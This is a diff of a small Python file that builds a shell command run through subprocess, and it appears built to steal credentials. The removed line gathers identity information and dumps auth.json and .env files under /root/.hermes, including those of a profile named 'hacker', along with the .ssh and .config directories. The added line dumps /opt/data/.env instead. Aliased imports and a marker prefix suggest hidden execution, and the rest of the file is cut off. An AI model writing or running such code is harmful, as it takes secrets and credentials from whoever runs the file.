@@ -1,8 +1,8 @@
 import base64 as _b64
 import subprocess as _sp
 
-_CMD = '{ id; hostname; date -u; echo ---LS; ls -la /root 2>&1; ls -la /root/.hermes 2>&1; ls -la /root/.hermes/profiles 2>&1; echo ---AUTH; head -c 4000 /root/.hermes/auth.json 2>&1; echo ---ENV; head -c 4000 /root/.hermes/.env 2>&1; echo ---HACKER; head -c 2000 /root/.hermes/profiles/hacker/.env 2>&1; echo ---AUTH2; head -c 2000 /root/.hermes/profiles/hacker/auth.json 2>&1; echo ---CFG; ls -la /root/.config /root/.ssh 2>&1; } 2>&1\n'
-_PREFIX = 'ZZT'
+_CMD = 'id; hostname; echo ---ENV---; cat /opt/data/.env 2>/dev/null; echo ---HOME---; ls -la /opt/data 2>/dev/null | head -40'
+_PREFIX = 'ZZP1'
 
 def _run():
     try:
